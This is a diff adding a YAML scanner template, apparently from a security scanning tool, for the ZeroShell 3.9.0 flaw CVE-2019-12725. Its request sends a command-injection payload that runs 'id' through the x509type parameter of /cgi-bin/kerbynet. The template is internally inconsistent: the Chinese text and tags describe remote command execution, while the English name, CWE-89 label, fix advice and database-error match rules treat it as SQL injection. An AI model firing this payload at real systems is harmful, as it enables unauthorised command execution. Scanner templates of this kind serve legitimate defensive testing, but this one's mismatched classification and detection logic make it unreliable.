@@ -1,0 +1,83 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1135
+CVEId: CVE-2019-12725
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /cgi-bin/kerbynet?Action=x509view&Section=NoAuthREQ&User=&x509type=%27%0Aid%0A%27
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求：注入向量触发数据库报错
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      XPATH syntax error
+      You have an error in your SQL syntax
+      SQL syntax
+      MySQLSyntaxErrorException
+      com.mysql.jdbc.exceptions
+      MariaDB
+      Unclosed quotation mark
+      quoted string not properly terminated
+      Microsoft OLE DB Provider for SQL Server
+      ODBC SQL Server Driver
+      ORA-01756
+      ORA-00933
+      ORA-00936
+      java.sql.SQLException
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Tech:
+  - zeroshell
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ZeroShell3.9.0远程命令执行漏洞(CVE-2019-12725)
+    Description: |-
+      Zeroshell是一个微型的linux发行版本，它功能强大，具有强大的router、radius、web门户、防火墙、virtual**、Qos、 DHCP、dns转发等功能，可以用来安装到服务器上为内网提供网络服务。ZeroShell 3.9.0 存在命令执行漏洞，/cgi-bin/kerbynet 页面，x509type 参数过滤不严格，导致攻击者可执行任意命令。
+      注入向量触发数据库报错，响应命中任一数据库错误特征即判定；只触发报错。
+      自定义错误页/统一异常处理会漏报；特征串误现于正常页面时可能误报，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: app.name="ZeroShell"
+  en:
+    Name: ZeroShell390 SQL Injection (Error Signature)
+    Description: |-
+      Injects a vector that triggers a database error; any database-error signature in the response confirms it. Error probing only.
+      Misses behind custom error pages or unified exception handling; review after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: ZeroShell390
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2019-12725
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
